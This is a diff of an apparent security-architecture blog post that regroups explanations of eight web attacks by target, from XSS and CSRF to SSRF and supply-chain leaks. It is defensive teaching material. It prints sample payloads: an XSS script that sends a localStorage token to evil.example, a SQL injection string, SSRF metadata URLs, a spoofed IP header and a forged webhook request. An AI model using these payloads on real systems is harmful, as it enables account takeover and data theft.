@@ -36,32 +36,46 @@ Pinning every major vulnerability class — plus distributed traffic and outage 
 
 ![Universal SaaS architecture map: security threats and traffic / outage / CAP boundaries](diagram:security-threat-map)
 
-Below is **how each of the eight attacks actually works step by step** (what the attacker sends → what the buggy component does → what breaks):
+Below is **how each of the eight attacks works step by step**, grouped by **who or what is actually targeted** (matching the architecture map from left to right, then the build pipeline at the bottom):
 
-1. **XSS (Cross-Site Scripting) — *Browser rendering flow*:**
-   An attacker sets their profile name or comment to `<script>fetch("https://evil.example/steal?t="+localStorage.token)</script>`. If your app inserts that string directly into HTML without escaping `<` into `&lt;` (for example via `innerHTML` or `dangerouslySetInnerHTML`), the victim's browser cannot tell it apart from your own code and executes it inside your site's origin — silently sending the victim's `localStorage` token or calling your API as them. *([XSS](/blog/xss-from-first-principles), [Strict CSP](/blog/strict-csp-vs-allowlists))*
+### A. Targeting the user's browser (Client-side)
 
-2. **CSRF (Cross-Site Request Forgery) — *Browser → Edge / BFF cookie flow*:**
-   A victim is already signed in to `app.example.com` (their browser holds a session cookie), then visits an attacker's page `evil.example`. That page contains a hidden `<form action="https://app.example.com/api/projects/123" method="POST">` that auto-submits via JavaScript. Because the request goes to `app.example.com`, the browser **automatically attaches the victim's session cookie**; if the cookie lacks `SameSite=Lax` and the server never checks `Origin`/`Sec-Fetch-Site`, the server executes the action as the victim. *([CSRF, CORS & SameSite](/blog/csrf-cors-and-samesite))*
+1. **XSS (Cross-Site Scripting) — *Target: end user's browser & session***
+   - **How:** An attacker sets their profile name or comment to `<script>fetch("https://evil.example/steal?t="+localStorage.token)</script>`. If your app inserts that raw string into HTML without escaping `<` into `&lt;` (e.g. via `innerHTML` or `dangerouslySetInnerHTML`), the victim's browser cannot distinguish it from your own code.
+   - **Impact:** The browser executes the attacker's JavaScript inside your site's origin, letting it steal `localStorage` tokens, read private screen data, or call your API as the victim. *([XSS](/blog/xss-from-first-principles), [Strict CSP](/blog/strict-csp-vs-allowlists))*
 
-3. **DDoS (Distributed Denial of Service), Brute-force & Origin Bypass — *Internet → Edge → Origin flow*:**
-   Either attackers flood costly endpoints (sign-in emails, search, uploads) from thousands of IPs to exhaust CPU and cloud budget, or they find your origin server's real IP (from old DNS records or certificate logs) and connect directly while forging `CF-Connecting-IP: 198.51.100.42` — rotating the fake IP header on every request to slip past CDN firewalls and IP rate limits. *([Rate limiting](/blog/rate-limiting-and-abuse-control), [Edge security](/blog/edge-security-layer))*
+2. **CSRF (Cross-Site Request Forgery) — *Target: logged-in user's browser cookie***
+   - **How:** A victim is already signed in to `app.example.com` (holding a session cookie) and visits an attacker's page `evil.example`, which auto-submits a hidden `<form action="https://app.example.com/api/projects/123" method="POST">`. Because the target is `app.example.com`, the browser automatically attaches the victim's session cookie.
+   - **Impact:** If the cookie lacks `SameSite=Lax` and the server skips `Origin`/`Sec-Fetch-Site` checks, the server executes the forged action as the victim. *([CSRF, CORS & SameSite](/blog/csrf-cors-and-samesite))*
 
-4. **IDOR (Insecure Direct Object Reference) & Broken Authorization — *Web (BFF) / API Client → Core API flow*:**
-   OWASP's #1 API vulnerability. A logged-in attacker (Tenant B) sees their own URL `GET /v1/projects/proj_102` and simply edits the request to `GET /v1/projects/proj_101` (or a leaked UUID) using their own valid login token. Because the API only checked *authentication* (is the token valid?) and queried `SELECT * FROM projects WHERE id = $1` without `AND tenant_id = $2`, it hands Tenant A's private data straight to Tenant B. *([AuthN vs AuthZ](/blog/authn-authz-and-idor))*
+### B. Targeting your servers, API, and data (Server-side)
 
-5. **SQLi (SQL Injection) & Data Tampering — *API → DB & Object Storage flow*:**
-   If a handler builds SQL with string concatenation like `"SELECT * FROM users WHERE email = '" + input + "'"`, an attacker enters `' OR '1'='1' --` and rewrites the query's logic to bypass login or dump the entire table. Broader **data tampering** happens when a buggy handler or over-privileged DB role overwrites immutable history rows, or when stored objects are silently modified without SHA-256 verification. *([DB-level integrity](/blog/database-level-integrity))*
+3. **DDoS (Distributed Denial of Service), Brute-force & Origin Bypass — *Target: edge & origin servers***
+   - **How:** Attackers either flood costly endpoints (sign-in emails, search, uploads) from thousands of IPs, or discover your origin's real IP (via old DNS or certificate logs) and connect directly while spoofing `CF-Connecting-IP: 198.51.100.42` on every request.
+   - **Impact:** CDN firewalls and IP rate limits are bypassed completely, exhausting your origin CPU, memory, and cloud budget. *([Rate limiting](/blog/rate-limiting-and-abuse-control), [Edge security](/blog/edge-security-layer))*
 
-6. **Malicious Uploads & Decompression Bombs — *API → Async Worker → Storage flow*:**
-   Frontend checks like `<input accept="image/png">` are bypassed with one `curl` command. An attacker renames an HTML/JS file to `logo.png` (MIME spoofing) or embeds `<script>` inside an SVG's XML; if the server trusts the filename instead of checking binary magic bytes and sanitizing SVGs, opening that file runs attacker code. Or they upload a 50 KB compressed PNG whose header claims 50,000 × 50,000 pixels, causing the image worker to allocate gigabytes of RAM on decode and crash with OOM (Out of Memory). *([Untrusted uploads](/blog/handling-untrusted-uploads))*
+4. **IDOR (Insecure Direct Object Reference) & Broken Authorization — *Target: other tenants' data in your API***
+   - **How:** OWASP's #1 API vulnerability. A logged-in attacker (Tenant B) sees `GET /v1/projects/proj_102` and manually requests `GET /v1/projects/proj_101` (or a leaked UUID) using their own valid token. The API checks *authentication* (valid token) but queries `SELECT * FROM projects WHERE id = $1` without `AND tenant_id = $2`.
+   - **Impact:** Tenant B reads, modifies, or deletes Tenant A's private records across tenant boundaries. *([AuthN vs AuthZ](/blog/authn-authz-and-idor))*
 
-7. **SSRF (Server-Side Request Forgery) & Forged Webhooks — *API ↔ External Services flow*:**
-   - **SSRF (outbound):** Your backend offers a "paste a URL to fetch a link preview" feature. Instead of a public site, the attacker submits `http://169.254.169.254/latest/meta-data/` (a cloud VM's internal credential service) or `http://127.0.0.1:6379` (internal Redis). Your server fetches it from inside the private network and leaks host IAM credentials or internal data back to the attacker. *([Preventing SSRF](/blog/preventing-ssrf))*
-   - **Forged webhooks (inbound):** Payment and email providers call your public `/v1/webhooks/*` URL with no user session cookie. Anyone who discovers that URL can `curl -X POST` a fake `"payment.succeeded"` JSON payload unless your server verifies the provider's cryptographic signature over the raw request bytes. *([Webhook security](/blog/webhook-security))*
+5. **SQLi (SQL Injection) & Data Tampering — *Target: database & object storage***
+   - **How:** If an API builds SQL via string concatenation (`"SELECT * FROM users WHERE email = '" + input + "'"`), an attacker inputs `' OR '1'='1' --` to rewrite the query logic. Broader tampering occurs when buggy handlers or over-privileged DB roles overwrite immutable history rows or swap stored objects.
+   - **Impact:** Attackers bypass auth, dump or wipe tables, or silently corrupt historical data and files. *([DB-level integrity](/blog/database-level-integrity))*
 
-8. **Supply Chain & Secret Leaks — *Build & Deploy Pipeline*:**
-   A developer accidentally commits a `.env` file containing DB passwords or API keys (deleting it in the next commit leaves it in git history forever), or a hijacked npm/PyPI package runs a malicious `postinstall` script during CI and exfiltrates deploy secrets before a single user request ever hits production. *([Secrets management](/blog/secrets-management), [Supply chain](/blog/supply-chain-security))*
+6. **Malicious Uploads & Decompression Bombs — *Target: async workers, storage & viewers***
+   - **How:** Frontend checks like `<input accept="image/png">` are bypassed with one `curl` command. Attackers upload HTML/JS renamed to `logo.png` (MIME spoofing), embed `<script>` inside an SVG, or upload a 50 KB PNG whose header claims 50,000 × 50,000 pixels.
+   - **Impact:** Opening unverified files runs attacker code, or the image worker allocates gigabytes of RAM on decode and crashes with OOM (Out of Memory). *([Untrusted uploads](/blog/handling-untrusted-uploads))*
+
+7. **SSRF (Server-Side Request Forgery) & Forged Webhooks — *Target: internal network & webhook handlers***
+   - **How (SSRF — outbound):** On a "paste URL for preview" feature, the attacker submits `http://169.254.169.254/latest/meta-data/` (cloud VM credential service) or `http://127.0.0.1:6379` (internal Redis), making your server fetch internal addresses on their behalf.
+   - **How (Forged webhook — inbound):** Because providers call your public `/v1/webhooks/*` URL with no user cookie, anyone who finds the URL can `curl -X POST` fake `"payment.succeeded"` JSON unless you verify cryptographic signatures over raw bytes.
+   - **Impact:** Cloud IAM credentials or internal services are exposed, or fake events corrupt billing and account state. *([Preventing SSRF](/blog/preventing-ssrf), [Webhook security](/blog/webhook-security))*
+
+### C. Targeting your build and deploy pipeline (Pipeline-side)
+
+8. **Supply Chain & Secret Leaks — *Target: git repo, CI runners & production credentials***
+   - **How:** A developer commits a `.env` file with DB passwords or API keys (which remains in git history even if deleted in the next commit), or a hijacked npm/PyPI package runs a malicious `postinstall` script during CI.
+   - **Impact:** Production credentials are stolen or backdoors ship to every user before a single live request arrives. *([Secrets management](/blog/secrets-management), [Supply chain](/blog/supply-chain-security))*
 
 ## Traffic spikes, network partitions, and CAP: Availability is part of security
 
